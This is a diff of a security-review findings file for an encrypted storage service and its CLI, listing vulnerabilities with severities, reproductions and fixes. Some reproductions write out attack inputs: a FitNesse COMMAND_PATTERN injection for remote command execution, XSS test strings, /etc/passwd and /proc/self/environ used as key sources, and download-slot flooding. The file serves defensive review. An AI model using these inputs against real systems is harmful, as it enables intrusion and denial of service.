+- Where: eds-cli/internal/commands/container.go, Tolk's estimator port
+- Reproduction: A short container passphrase was accepted, and TOLK_KDF_ITERATIONS lowered the PBKDF2 cost of the release binary.
+- To close it: One estimate of fixed Unicode data shared by the stone and Tolk (OPS4-6)
+- Fix reviewed on iteration/round-2: 14d3e6b6, e6ea413c (F2; combined tree RED)
 
 ### CLI-6: Tolk agent has no peer check; same-user processes get sessions and E2E account keys
 
-- Severity: Info
-- Status: Open (partly fixed in 002936da): the kernel peer check (Linux, macOS), a private socket and a non-dumpable agent are in; a process of the same user can still use the agent, as with ssh-agent.
-- Confirmation: SUSPECTED (by design, like ssh-agent)
-- Found by: OPS-11; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: eds-cli/internal/agent/agent.go:134-198 (ops `session`, `secrets`, `load`), socket.go (directory 0700 and owner check, socket 0600 after a short umask window)
-- Attacker position: Any process of the same user (malware, a plugin, a sandboxed app with the same UID).
-- Attack: Talk to the agent socket.
-- Evidence: Reading only.
-- Impact: It can take bearer tokens, the account key for chambers and the status key, and replace the container (`load`); the agent process is not marked non-dumpable.
-- Suggested fix: SO_PEERCRED check, `prctl(PR_SET_DUMPABLE,0)`, create the socket with umask 077 before `listen`, document the trust boundary.
+- Severity: Info; SUSPECTED
+- Status: Partly (002936da); rest: see details. peer check, private socket and non-dumpable agent are in; a process of the same user can still use the agent (ssh-agent model); rounds 2-4 ops list CLI-6 as known open
+- Where: eds-cli/internal/agent/agent.go, socket.go
+- Reproduction: A process of the same user talks to the agent socket and gets sessions and account keys.
+- To close it: Document the trust boundary (same user is trusted) or accept it
 
-### CLI-7: Downloads in Tolk are unbounded and follow the server blindly (disk fill, symlink through partial-file side files)
+### OPS-2: eds.sh and container-store.sh do not check the ownership or mode of what they use in /tmp
 
-- Severity: Info
-- Status: Fixed (002936da): downloads are bounded and written safely; an interrupted network download keeps its part for resuming.
-- Confirmation: SUSPECTED
-- Found by: OPS-12; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: eds-cli/internal/client/client.go:50 (`Content: &http.Client{}` without limit), commands/transfer.go:484-520 (`.eds-part` and `.eds-part.etag` next to the target, `os.OpenFile` follows an existing symlink)
-- Attacker position: Hostile stone; a local user who can plant a symlink in a shared download directory.
-- Attack: A hostile stone sends an endless body; a planted `name.eds-part` symlink makes Tolk write through it.
-- Evidence: Reading only.
-- Impact: Disk fill; writing through a planted symlink.
-- Suggested fix: `O_NOFOLLOW`/`O_EXCL` for the part file, optional size cap by the announced total.
+- Severity: Low; CONFIRMED
+- Status: Open. code: container-store.sh still does mkdir -p "${XDG_RUNTIME_DIR:-/tmp}/eds-containers-$(id -u)" without owner or mode check; round-4 ops: known open
+- Where: accessories/podman/container-store.sh, eds.sh
+- Reproduction: Pre-create /tmp/eds-containers-<victim uid> with mode 777; Podman's runroot then lives in it.
+- To close it: install -d -m 700 and verify owner and mode, or fall back to a project directory
+
+### OPS-3: eds.sh creates the logs directory and log files readable by other users; eds.env mode is neither set nor checked
+
+- Severity: Low; CONFIRMED
+- Status: Open. code: eds.sh still does mkdir -p "${logsDir}" without umask; round-4 ops: logs 0775 with 0644 files
+- Where: eds.sh (logs directory), accessories/podman/logs
+- Reproduction: Another local user reads the logs directory and eds.env.
+- To close it: umask 077 for the logs, warn when eds.env is not 600, chmod in RUNNING.md
+
+### OPS-4: Container hardening is minimal (default capabilities, writable root file system, writable jar, unpinned base image, no process-level flags)
+
+- Severity: Low; SUSPECTED
+- Status: Open. code: Containerfile still has chown -R eds:eds /app and a base image by tag; round-4 ops confirmed the jar is writable (touch /app/eds.jar)
+- Where: accessories/podman/Containerfile
+- Reproduction: Inside the container the runtime user can rewrite /app/eds.jar.
+- To close it: Jar root-owned 444, --cap-drop=ALL, no-new-privileges, read-only root, base image pinned by digest
+
+### OPS-5 / R2-OPS-8: Supply chain gaps: no Go vulnerability scan, no Maven wrapper checksum, unverified Node download, CI actions not pinned
+
+- Severity: Low; CONFIRMED
+- Status: Open (parked fix). code: build.yml still has permissions: commented and actions by tag (@v4, @v0, @v6); round-4 ops: govulncheck finds 11 reachable standard-library advisories with go1.26.8, no Go scan or toolchain pin
+- Where: .github/workflows/build.yml, eds-cli/go.mod, mvnw
+- Reproduction: n/a (configuration review): CI and build use unpinned actions and no Go scan.
+- To close it: permissions contents: read, actions pinned by SHA, govulncheck and a toolchain line, wrapper checksum, verified Node archive
+- Fix reviewed on iteration/round-2: 770ae229 (unused grype suppressions named, partial; F4; combined tree RED)
+
+### OPS-6: Failed logins, locks and busy answers leave no audit trail
+
+- Severity: Low; CONFIRMED
+- Status: Open. code: no log of a refused credential check or a lock in AuthAttempts/LoginDelay (only an aggregate busy WARN in PassphraseLimit); rounds 3 and 4 ops: known open
+- Where: services/CommonService.runRequest, managers/AuthAttempts.java, LoginDelay.java
+- Reproduction: A refused login is logged only as INFO "completed in N ms", with no name, source or result.
+- To close it: Log outcome, hashed account, source and lock state of every refused credential check at WARN, rate-limited
 
 ### OPS-7: Documentation versus reality
 
-- Severity: Info
-- Status: Open
-- Confirmation: CONFIRMED (read and run)
-- Found by: OPS-13; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: RUNNING.md:1385-1388 ("Passphrases are never taken from a flag or another environment variable": true for passphrases, but the invitation link in argv, CLI-4, and `TOLK_KDF_ITERATIONS`, CLI-5, are not mentioned); RUNNING.md:281 (eds.env "holds the password" without the file mode, OPS-3); RUNNING.md:419 (the API listens on every address with `java -jar` and plain HTTP is `enabled` by default: documented, confirmed `*:18106`)
-- Attacker position: n/a.
-- Attack: n/a.
-- Evidence: Kept claims, all tested: management port bound to 127.0.0.1 with `java -jar` and showing only health (/q/metrics, /q/openapi, /q/swagger-ui, /q/dev, /q/info 404); masterkey file mode 600 from `masterkey generate`; MasterKey passed by mount, not command line; config file 0600 in a 0700 directory, written by temp file and rename; "Nothing decrypted is written to disk" (the agent gets the container over a stdin pipe).
-- Impact: Misleading documentation.
-- Suggested fix: Add the three points to RUNNING.md or fix the behaviour; also say that the brute-force lock is off by default (AUTH-1), that a proxy rate limit is needed (AVAIL-2) and that the first request claims a fresh stone (ACCESS-4).
+- Severity: Info; CONFIRMED
+- Status: Open. Not verified in detail: round-4 ops lists OPS-7 in general as known open; the three RUNNING.md points were not re-checked line by line
+- Where: RUNNING.md
+- Reproduction: RUNNING.md said passphrases are never taken from a flag or environment variable while the invitation link and TOLK_KDF_ITERATIONS were.
+- To close it: Add the points to RUNNING.md (lock off by default, proxy rate limit, claim) or fix the behaviour
 
-## Checked and found sound
+### R2-AUTHZ-7: Account names with no-break spaces are accepted, so a look-alike of any account can be made (INPUT-1 fix incomplete)
 
-Grouped by topic; each bullet names the reviewers who tried it.
+- Severity: Low; CONFIRMED; caused by b4007a18
+- Status: Partly (1d4bc290); rest: AUTHZ4-7. round-3 authz/blackbox re-attack: partly, spaces closed but invisible marks and variation selectors remain: AUTHZ3-2 (same as BLACKBOX3-2)
+- Where: eds-api/.../requests/AbstractRequest.java (checkName, normalisedName, isForbiddenInName)
+- Reproduction: inviteMember with newAccountName 'alice' plus U+00A0 (or U+2007, U+202F, an inner NBSP) next to an existing 'alice': accepted.
+- To close it: Refuse or strip all Character.isSpaceChar code points at the ends and every space but U+0020 inside; consider NFKC.
+- Owner decision: NFKC / allow-list and skeleton rule for account names (the owner backlog: account names)
 
-- Access control matrix on data (AUTHZ, BLACKBOX): metadata, content download, download token, folder listing, upload, thumbnail, update/rename, copy and move to a Circle, delete, each from a Member of no Circle, READ, WRITE, another Circle's administrator and the System Administrator (not a Trustee): only WRITE and ADMIN may write; READ may read and make tokens; the others get 403/404 on every cell, and a foreign object gives the same answer as an unknown id (no existence oracle for data, folders, features, entries; a foreign `folderId`/`targetFolderId` answers \"not a folder\"). Mixed ids (READ in c1, WRITE in c2) cannot be used to change an object of c1; ADD with a folder of another Circle is refused.
-- Circle and Trustee matrix (AUTHZ, BLACKBOX): rename, rotate, delete, features, add/alter/remove Trustee, set secrets refused for non-administrators and other Circles' administrators; READ and WRITE cannot promote themselves or others; a Trustee may leave but not remove others; the last Trustee cannot leave; the System Administrator cannot add himself and has no data access without being a Trustee; `createCircle` ignores `memberId` for non-administrators.
-- Roles (AUTHZ, BLACKBOX): a second administrator can create and delete STANDARD accounts, rename Circles, set settings and status keys, but cannot create, alter or delete administrators, delete the first administrator, call the MasterKey operation or read Circle data without being a Trustee (what it can do beyond that is ACCESS-1); `createMember`, `alterMember`, `deleteMember`, settings, status, features, MasterKey are refused for STANDARD; mass assignment of `memberRole`, `memberId`, `circleId`, `trustLevel`, `action`, `added`, authorship fields is ignored; role changes are read live on each request; the display name of another Member cannot be changed.
-- Invitations (AUTHZ, CRYPTO, BLACKBOX): non-admin without Circle, non-admin in the Circle, admin of another Circle and `memberRole: ADMIN` are refused; an invitation never gives the ADMIN role; the token (256 bits) is single use when sequential; an unknown name, an account without invitation and a wrong token give the same refusal (two HMACs, constant-time compare); a pending name cannot be invited twice.
-- Authentication and sessions (AUTHZ, CRYPTO, BLACKBOX, HTTP): missing, empty, malformed and wrong-type credentials, a session of another user, `credentialType` confusion, a download token or status key used as Session and vice versa are refused; `accountName` in a Session request is ignored; session token 256 bits, only an HMAC stored, keys derived with HKDF and bound to member and expiry; absolute expiry enforced (62 s test with a 1-minute setting); logout ends only its own Session; a new passphrase, invalidate and deletion end all Sessions and download tokens; Sessions cannot log in, change the passphrase, rename or invalidate the account; truncated, extended and zero tokens refused; more than the per-member maximum ends the oldest; query-string session tokens are not accepted; `mustChangePassphrase` accounts get 428 everywhere except login, logout, own fetch and the passphrase change (REST, legacy API, download token, socket); own account delete/invalidate need the passphrase.
-- Timing and answers (CRYPTO, HTTP, BLACKBOX): with default settings 40 interleaved wrong logins each for an existing account, an unknown name, a pending-invitation name and the administrator had the same median (about 0.21 s) and the same message (0.24 s vs 0.26 s in BLACKBOX); the oracle exists only through a circleId (AUTH-3) or after an iteration change (AUTH-8).
-- Lock mechanics when on (CRYPTO): the counter is incremented atomically in a transaction of its own before the check, so parallel requests cannot make more guesses than the limit; case variants, whitespace and 30 parallel requests hit one counter; a locked account is answered like a wrong passphrase after the same work; a right passphrase clears and a new passphrase ends the lock.
-- Passphrase handling (CRYPTO, BLACKBOX): the entropy floor catches repeats, sequences, leet words and name-based passphrases and refuses weak ones at claim, create, change and acceptance (but see CRYPTO-1); a changed passphrase gets new keys and wraps all Circle Secrets anew under the Circle locks; an administrator-made account must change its passphrase first; the numeric lock, window and place settings are range-checked.
-- Trustee removal and rotation (CRYPTO, DATA, AUTHZ): after removal the member's Session, passphrase request, download token and socket access are refused at once (`LEFT ... access ended`); the Circle Secret rotates (explicit and lazy) and data stays readable for the remaining Trustees throughout (6 reads during a rotation); after 70+ concurrent rotations with writes every object has the active key and decrypts.
-- Download tokens (AUTHZ, HTTP, BLACKBOX, RUNE, CRYPTO): valid only for the object they were made for (AAD), refused after tampering, after removal from the Circle, after logout, after content replacement and after a passphrase change; not usable as Bearer, on other endpoints or for upload; Authorization header wins over `?token`; range and HEAD work; no token in the stone log; the Rune client keeps them in memory only.
-- Cryptographic bindings (CRYPTO, DATA): Trustee wraps are bound to Circle, Member and key id on both layers; member private keys to external id and algorithm (and expiry for session copies); Data Objects to circle id, object id and secret version with per-write random salt; invitation grants to invited member and Circle; download tokens to the object id; the MasterKey outer layer adds version and algorithm; STREAM chunking (last-chunk flag, index in the nonce, header in AAD) defeats truncation, extension, reordering and swapping; HybridKem binds the transcript; randomness is SecureRandom everywhere (PBKDF2 salt 128 bits, redrawn on passphrase change); no key/nonce pair repeats on rotation. A database writer who drops or swaps parts makes the download fail (truncated stream or 500), never silently wrong content.
-- Peers channel as seen by a database user (DATA, CRYPTO): messages are sealed with the MasterKey with the sender in the AAD; forging, altering the sender, replay after the 120 s window, replay of a heard number, messages from before the stone connected and wrong versions are dropped before delivery; a stone without the MasterKey cannot say anything (the only weakness is the assembly step, PEER-1).
-- Database and queries (DATA): all 162 uses of createQuery, createNamedQuery, createNativeQuery, prepareStatement and createStatement read: every value bound, the three dynamic ones build only from constants or `?` counts, the LIKE prefix escapes `!`, `%`, `_`; name uniqueness races (16 concurrent addData with case variants, createCircle, createMember): exactly one winner, no duplicates; the stored-bytes counter equals the sum of the parts after churn, aborted uploads and concurrent uploads; deleteCircle cascades completely and the root folder cannot be deleted by API; schema creation by two stones at once works (advisory lock) and the version row refuses a newer or too old schema; the lock order for deleting a Member refreshes after the lock; the first-claim race over two stones gave one System Administrator.
-- Requests and parsing (HTTP, BLACKBOX): JSON over 16 MiB gets 413, chunked JSON 411, unauthenticated 60 MB PUT 401 in 0.1 s; depth 200000, huge numbers, malformed JSON, invalid enums, duplicate keys, unknown fields give 400/406 without stack trace; 2178 (HTTP) and 22,324 (BLACKBOX) fuzzed requests over every operation produced no class names, SQL or stack traces in answers (the leaks that exist are INPUT-3); other content types give 415; path traversal variants, TRACE, PATCH, unknown methods give 404/405; header limits (15 KB Authorization 401, 30 KB header 431, 10 KB URL 414) and CRLF injection in query, path, Range, If-Range, Content-Type fail safely.
-- Content serving (HTTP, BLACKBOX, RUNE, AUTHZ): only jpeg/png/webp/mp4/webm inline; svg and html as `application/octet-stream` attachment with nosniff, CSP `sandbox`, CORP same-origin, `Cache-Control: private, no-store` and `Referrer-Policy: no-referrer`; Range requests (single, suffix, open ended, inverted, multiple, overflowing, 5000 ranges, control characters) correct; thumbnails accept only images and 256 KiB; invalid media types (CR LF) are rejected; streaming upload needs WRITE in the object's Circle and refuses folders, entries and thumbnails.
-- Features and calendar (AUTHZ, BLACKBOX): only the System Administrator declares features; only a Circle administrator switches them; `event` add needs WRITE, `activity` add needs ADMIN; change/remove of an event by author or administrator, of an activity by an administrator only; entries of c1 are not reachable through c2's feature path; the generic data API refuses to touch entries and feature folders; switched-off features are hidden; the same manager serves REST, legacy API and socket.
-- WebSocket (AUTHZ, HTTP, BLACKBOX): the first frame must be AUTH (else 1008), AUTH within 10 s, bad or duplicate AUTH refused, frames over 64 KiB closed with 1009, a 20000-frame flood closes the connection without harming the stone, `JOIN` needs READ, a non-member's JOIN/SIGNAL/LIST/ADD/GET/COUNT is refused and an unknown Circle gives the same 403 as a foreign one; access ends at once when the Trustee is removed; Origin is not checked but the token in the first frame prevents cross-site hijack.
-- Transport, CORS, management (HTTP, AUTHZ, CRYPTO, OPS): no cookies anywhere (no CSRF surface), CORS headers only for the configured origin, JSON endpoints need `application/json` (preflight cross-origin); TLS 1.2/1.3 only, misconfigured TLS fails closed, `EDS_INSECURE_REQUESTS=disabled` leaves only HTTPS; the management interface is bound to 127.0.0.1 by default and shows only `/q/health` (counts and DB kind; `/q/metrics`, `/q/dev`, `/q/info`, `/q/openapi`, `/q/swagger-ui`, `/q/arc` are 404); no dev or actuator endpoints, no source maps.
-- MasterKey (HTTP, CRYPTO): only `file:` (no host) and https, no redirects, size and time bounded, error text without the URL; once unlocked only the System Administrator can use it and the passphrase is checked before any URL is read; a different secret is refused; no secret, token or key appeared in the stone log (grep of every secret used).
-- Rune (RUNE): no `eval`, `new Function`, `document.write`, `insertAdjacentHTML`, `outerHTML`, `srcdoc`, `DOMParser`, `window.open` or `on*` attribute from data; the 5 `innerHTML` uses take constants; a headless Chromium run with `<img onerror>`, `<script>`, `<svg onload>`, `<iframe srcdoc>`, `javascript:` and markdown-style links in display name, Circle name, chat, calendar fields, location note and file names showed everything literally (`window.__xss` undefined, no elements created); no Markdown or linkification; CSP on app paths has no `unsafe-inline`/`unsafe-eval`, with X-Frame-Options DENY, Referrer-Policy and nosniff; previews only image/video in `<img>`/`<video>`; service worker caches only the app shell, never `api/` or `q/`; invitation token and chamber secret stay in the URL fragment and are removed with `history.replaceState`; WebSocket authenticates by frame; no `message` listener on window; account key non-extractable; Stones window renders remote status as text and sends the stone key only as an Authorization header with `credentials: 'omit'`; the bundle has two font packages and exact-pinned dev tools with integrity hashes, no CDN.
-- Tolk and operations (OPS): standard `crypto/tls` verification (MinVersion 1.2, no `InsecureSkipVerify`), Bearer token in a header or the first WebSocket frame, never in a URL; config.json AES-256-GCM with PBKDF2-HMAC-SHA256 600k, 0600 via temp file and atomic rename, passphrases only from prompt, stdin or file; the agent socket directory must be 0700 and owned by the user, socket 0600, handover over a pipe; `LocalName` removes `/`, `\` and NUL, existing files are not replaced without `--force`, the TUI uses `O_EXCL`; the WebSocket client checks RFC 6455 and caps messages at 1 MiB; JSON answers capped at 16 MiB, `--output json` and `chat --plain` escape control characters; calendar export escapes line breaks in ICS fields; eds.sh and `stone` run the container as UID 1001, mount the MasterKey read-only, pass secrets by name, publish ports on 127.0.0.1, do not publish the health port, validate the instance name, use `umask 077`, read the env file with sed without executing it; logs hold no credentials, sessions or bodies and a CR/LF in an account name did not forge a log line; dependency pinning (vendored Go modules, Maven versions as properties with a Quarkus BOM, justified `.grype.yaml` ignores).
-- Races and integrity (BLACKBOX, DATA): parallel Circle-name and member-name creation, rename to the same name, add data while deleting the Circle, reads while deleting a Member and parallel fresh-stone claims gave exactly one winner, no 500 and no orphan (except AUTH-5 and DATA-4).
+### R2-HTTP-2: Slow-reading downloads still lock every other download out of the stone (AVAIL-1 fix bypassable)
 
+- Severity: Medium; CONFIRMED; caused by 95e790fe
+- Status: Partly (974b6000); rest: HTTP4-4. round-3 http re-attack: broken from another angle (never-reading client reconnecting every 58 s keeps all places): HTTP3-2
+- Where: eds-core/.../stream/ContentStreamer.java, WriteDeadline.java, StreamLimit.java
+- Reproduction: Three Members open 6+6+4 downloads of a large object and read 128 KiB every 5 s: all 16 stone places stay taken and any new download gets 503.
+- To close it: Minimum throughput per download and a total deadline, places per source as well as per Member.
+- Owner decision: stream pace floor 32 KiB/s and fair shares best effort (the owner backlog)
+
+### R2-HTTP-6: Many sources holding one pre-AUTH WebSocket place each keep every real user out of the live channel
+
+- Severity: Low; CONFIRMED; caused by 29a3af17
+- Status: Partly (5c45a011); rest: see details. round-3 http re-attack: partly held, the hold attack fails but a churn flood from 256 sources still evicts some real AUTHs (no later id); round-3 blackbox: held; round-4 not re-run
+- Where: eds-core/.../socket/PreAuthSlots.java (eviction rule); SocketHub.java
+- Reproduction: From 256 addresses keep one WebSocket open without AUTH each and reopen every 4 s: a real user's socket is closed 'Too many connections wait for AUTH'.
+- To close it: Take AUTH in the upgrade request, or evict the oldest waiting connection globally when full; key IPv6 sources wider.
+
+### R2-HTTP-7: Readiness says 'EDS is ready' while the stone is locked
+
+- Severity: Low; CONFIRMED
+- Status: Open. round-3 http: owner question, not re-reported; the owner backlog lists it undecided
+- Where: eds-core/.../EDSHealthCheck.java (settings.isReady only); RUNNING.md readiness
+- Reproduction: Start a stone with accounts and no MasterKey source; GET /q/health on the management port answers UP 'EDS is ready' while requests answer 'EDS is locked'.
+- To close it: Report DOWN (or a separate locked check) while the MasterKey is not loaded.
+- Owner decision: readiness (health) while the stone is locked: report not ready?
+
+### R2-DATA-8: One row which fails (seal or AAD) stops the MasterKey replacement for good
+
+- Severity: Low; CONFIRMED; caused by b6fbd159
+- Status: Accepted. round-3 crypto: 'as decided', data: 'changed as designed' (bad rows named, others sealed, no take-over until repaired, documented); one bad row still holds it off
+- Where: eds-core/.../managers/MasterKeyRotationManager.java (rewrap, stale)
+- Reproduction: Damage one trustee row's binding during a replacement: the job stops with 'Tag mismatch' every minute and never finishes.
+- To close it: Count and log failing rows, set them aside and let the operator finish knowingly; do not loop.
+
+### R2-DATA-12: EDS_RESEAL_ON_START reseals at every start while it is set
+
+- Severity: Info; SUSPECTED; caused by f9ed7aa8
+- Status: Open. round-3 and round-4 data: unchanged, not reported again; code at feature/refactor: RowResealer.requested() has no one-shot guard
+- Where: eds-core/.../ManagementBean.java (loadMasterKey); model/RowResealer.java (requested)
+- Reproduction: Leave EDS_RESEAL_ON_START set in the deployment, change rows with SQL, wait for a restart: the changes are resealed with only WARN lines.
+- To close it: Require a value naming the start (nonce stored in a sealed setting after use), refuse to run twice with the same value.
+
+### R2-OPS-2: eds.sh fitnesse start runs FitNesse on every interface without authentication, which allows remote command execution as the developer
+
+- Severity: Medium; CONFIRMED
+- Status: Partly (f4b07f46); rest: OPS4-5. round-3 ops re-attack: mostly held (-lh, login for edit/test), partly broken: replace responder writes without auth (OPS3-2); round-4 ops: OPS-2 held
+- Where: eds.sh (fitnesse start: java -jar fitnesse-standalone.jar -p); RUNNING.md FitNesse section
+- Reproduction: From the LAN save a FitNesse page defining COMMAND_PATTERN, mark it a test and GET ?test: the command runs as the developer.
+- To close it: Bind to loopback, require authentication, prefer command mode for suites, warn in RUNNING.md.
+
+### R2-OPS-11: The docs and texts disagree with the code on the claim code, the database and the MasterKey
+
+- Severity: Info; CONFIRMED; caused by 04298471; 69635fff; b6fbd159; a847470b
+- Status: Partly (9d98cab1, c9d08bc1, 9a5abdd2); rest: see details. no re-attack in rounds 3/4; code at feature/refactor: template, README, Tolk text, 'never changed' fixed, but ClaimCode.java banner still says 'kept in memory only' while it goes to eds.log; no later id
+- Where: eds-core/.../managers/ClaimCode.java (banner); podman/stone (template); RUNNING.md; release/README.txt; Tolk account.go
+- Reproduction: Compare the claim banner in eds.log ('kept in memory only'), the stone settings template, RUNNING.md Network Exposure, release README and Tolk's 'nobody can recover it' with the code.
+- To close it: Update the texts; say the claim code is in the log file and point it out in log shipping notes.
+
+### AUTHZ3-2 / BLACKBOX3-2: Account names with invisible combining marks and variation selectors are accepted: pixel-identical look-alikes of any account (AUTHZ-7 fix incomplete)
+
+- Severity: Low; CONFIRMED
+- Status: Partly (c03b7113, 469d6148); rest: AUTHZ4-7, BLACKBOX4-6. round-4 re-attack: partly, listed code points refused but U+2D7F, U+1BC9D and alternating mark stacks remain (AUTHZ4-7)
+- Where: eds-api/.../requests/AbstractRequest.java (isPlainAccountName, isForbiddenInName)
+- Reproduction: Rename the own account to alice+U+FE0E (or invite alic+U+034F+e); the stone accepts it and the member list shows two names rendering as alice.
+- To close it: Refuse every Default_Ignorable_Code_Point and marks without a visible base, or keep a UTS #39 skeleton and refuse colliding names
+- Owner decision: account names allow-list and skeleton (+ allowed? i/I/l/1 merges, NFKC for others)
+- Fix reviewed on iteration/round-2: ed39641d, d6e6f09e, 22649cb9 (F2 review: AUTHZ4-7 code points refused; look-alikes F2-5 remain)
+
+### HTTP3-2: Three Members keep every stream place with downloads they never read, renewed each minute
+
+- Severity: Medium; CONFIRMED; caused by 974b6000
+- Status: Partly (3e24b752); rest: HTTP4-4. round-4 re-attack: partly, from one source the fair share revokes but spread over 16 sources the victim gets 503 (HTTP4-4, same as BLACKBOX4-1)
+- Where: eds-core/.../stream/StreamLimit.java, ContentStreamer.java, RateFloor.java; DataService.java
+- Reproduction: Three Members open 6+6+4 downloads of a large object without reading, close and re-ask every 58 s; the Stone Administrator gets 503 on every download.
+- To close it: Count places per source and Member with history, a short first-byte grace, and a queue for freed places
+- Owner decision: fair shares of stream places are best effort (many accounts and addresses still win)
+- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: HTTP4-4/BLACKBOX4-1 held, admin 200 6/6 from 16 sources)
+
+### HTTP3-4: The login and every other passphrase request don't tell in the contract that they answer 503 SERVICE_BUSY
+
+- Severity: Info; CONFIRMED; caused by 55baa707
+- Status: Partly (67a1c5f3); rest: HTTP4-7. round-4 re-attack: held for the text of /members/login; the HTTP statuses and the budget case are HTTP4-7
+- Where: eds-core/.../services/openapi/ReturnCodeCauses.java, OperationDocumenter.java; openapi.json
+- Reproduction: Send 30 parallel wrong logins for one name from one address; 22 are answered 503 although /members/login lists no 503 in openapi.json.
+- To close it: Add SERVICE_BUSY to every operation that checks a passphrase and name the login delay in its cause
+- Owner decision: 503 for the login delay refusal; per-source brute-force lock
+- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: HTTP4-7 contract held)
+
+### DATA3-1: An upload deadlocks with the deletion of its Circle; on H2 an upload makes the deletion fail
+
+- Severity: Low; CONFIRMED; caused by 00ae132a
+- Status: Partly (d106c886); rest: DATA4-1. round-4 re-attack: held for the upload, broken for the neighbouring rotation end (DATA4-1); the fix itself caused DATA4-2 and DATA4-3
+- Where: eds-core/.../managers/UploadDataManager.java; AbstractManager.java (confirmTrustee); ProcessCircleManager.java (deleteCircle)
+- Reproduction: Bob streams a slow PUT /data/{id}/content; Alice deletes the Circle 2 s later; PostgreSQL reports deadlock 40P01 (H2 refuses the delete).
+- To close it: Take locks in one order: delete locks the content rows before Trustee rows, or the upload holds its Trustee row first
+- Owner decision: delete of a Circle answered busy while writes are in flight, or mark the Circle as being deleted?
+- Fix reviewed on iteration/round-2: 58710626 (F3 review: DATA4-1 closed)
+
+### RUNE3-5: The account recovery code goes to the system clipboard with Copy and is never cleared; selecting it on open may fill the primary selection
+
+- Severity: Low; SUSPECTED; caused by c9d08bc1
+- Status: Partly (bc4f9a69); rest: AUTHZ4-8. round-4 re-attack: PARTLY, dialogs clear on close and no preselect, but the timer fails without focus and other secrets are not covered (RUNE4-3, also AUTHZ4-8)
+- Where: eds-quarkus/src/main/webui/src/components/recovery-code-dialog.ts; keys-dialog.ts
+- Reproduction: Press Copy in the recovery-code dialog and close it; the code stays in the clipboard and its history.
+- To close it: Prefer print/download; clear the clipboard on close if it still holds the code; don't preselect the field
+- Fix reviewed on iteration/round-2: d0b7ecbd, b211b314 (F4 review: F4-5 overwrite/pagehide gaps remain)
+
+### OPS3-2: FitNesse's replace responder writes pages without authentication despite the secure-write marks; COMMAND_PATTERN injection survives the lock-down
+
+- Severity: Low; CONFIRMED; caused by f4b07f46 (partial)
+- Status: Partly (e96ce24a); rest: OPS4-5. round-4 re-attack: held for page writers (replace etc. 404), partly: saveAccount still writes without login (OPS4-5)
+- Where: eds.sh (fitnesse start); eds-testing/FitNesseRoot properties; RUNNING.md
+- Reproduction: With FitNesse started as eds.sh does, GET /EDS?responder=replace&replacementString=<!define COMMAND_PATTERN ...> without credentials; the page is changed (200).
+- To close it: Run suites in command mode, disable or gate every state-changing responder, add CSRF protection, document loopback-only use
+- Owner decision: FitNesse guard needs javac+jar at start; which responders to remove
+- Fix reviewed on iteration/round-2: d9235b94, 5c81a19e (F4 review: all 53 writers 404/401; CSRF with a logged-in browser remains F4-2)
+
+### BLACKBOX3-5: The passphrase floor counts invisible characters and lets keyboard zig-zags through
+
+- Severity: Low; CONFIRMED
+- Status: Partly (443e12de); rest: AUTHZ4-5. round-4 re-attack: partly, invisible characters and zig-zags refused, separators and doubled parts with a separator pass (BLACKBOX4-2, same as AUTHZ4-5)
+- Where: eds-core/.../jce/EntropyVerifier.java; RUNNING.md (passphrase floor)
+- Reproduction: createMember with password interleaved with CGJ, or 1q2w3e4r5t6y7u8i9o0p, is accepted.
+- To close it: Drop Cf/Mn/default-ignorable and NFKC-fold before measuring; detect two-row keyboard walks or check a breach list
+- Owner decision: passphrase estimator false refusals near the floors, dense scripts cost
+- Fix reviewed on iteration/round-2: 14d3e6b6, e6ea413c (F2 review: separators held; F2-1 alphabet regression and F2-4 counters remain)
+
+### BLACKBOX3-7: The claim of a fresh stone accepts a world-readable system file (e.g. /etc/os-release) as its MasterKey source
+
+- Severity: Low; CONFIRMED
+- Status: Partly (69da6e0b); rest: BLACKBOX4-3. round-4 re-attack: held for /etc/os-release, /etc/passwd, 0644 copies; broken for /proc/self/environ (BLACKBOX4-3)
+- Where: eds-core/.../managers/MasterKeyManager.java (claim path); jce/MasterKeyFileMode.java
+- Reproduction: On a fresh stone with a claim code, POST /masterKey with url file:///etc/os-release; answered 200 MasterKey unlocked.
+- To close it: Refuse a request-named file: source readable by group or others, and/or low-entropy text sources
+- Owner decision: pseudo-filesystem/ownership refusals also for the starting source; exposed starting file only warns
+- Fix reviewed on iteration/round-2: 42796025 (F3 review: /proc/self/environ link refused)
+
+### AUTHZ4-1: A Trustee row added while the Member rotates their keys is wrapped to the old keys: the Circle stays unreadable and every later key rotation fails
+
+- Severity: Medium; CONFIRMED; caused by independent (missed by the lock-order pass of d106c886)
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (58710626); feature/refactor has no Member hold before the Circle lock in addTrustee
+- Where: eds-core/.../managers/ProcessTrusteeManager.java:100-124; ProcessMemberManager.java:718-751 rekeyMember
+- Reproduction: Carol runs POST /members/rotateKeys; 0.4 s into it alice (Circle ADMIN) adds carol as Trustee; carol's read of the Circle and every later rotateKeys answer 591.
+- To close it: Hold the target Member row FOR SHARE before the Circle lock in addTrustee/addToCircle/createCircle-for-owner, or let rekeyMember re-read the Trustee rows after the Circle locks
+- Fix reviewed on iteration/round-2: 58710626 (F3 review: closed, 24 timed races held)
+
+### AUTHZ4-2: A WRITE Member adds calendar entries for other people and room-wide days off: the stone checks only the kind, Rune places every entry by the people named in it
+
+- Severity: Medium; CONFIRMED; caused by independent (calendar permissions of round 2)
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (57d7c494, 217864b7); feature/refactor Rune still places an event by its For list
+- Where: webui/src/features/calendar-kinds.ts; components/calendar-pane.ts:861-917; FeatureManager.java:389-395
+- Reproduction: bob (WRITE) posts a calendar entry of kind event whose ICS names X-EDS-FOR alice,carol and X-EDS-DAY off: 200, shown in their columns and as a room day off.
+- To close it: In Rune and Tolk show an event only in its author's column without day off (or expose a plain for-others flag to the stone)
+- Fix reviewed on iteration/round-2: 57d7c494, 217864b7 (F3 review: held; reminders gap F3-3 fixed by 217864b7)
+
+### AUTHZ4-3: Invitation acceptance through any endpoint but updateMember skips all field validation: bidi/NUL display names, unchecked public keys, oversized vaults
+
+- Severity: Low; CONFIRMED; caused by c03b7113
+- Status: Open (parked fix). code at feature/refactor: ProcessMemberManager:124 still processes INVITATION for any action; fix only on iteration/round-2
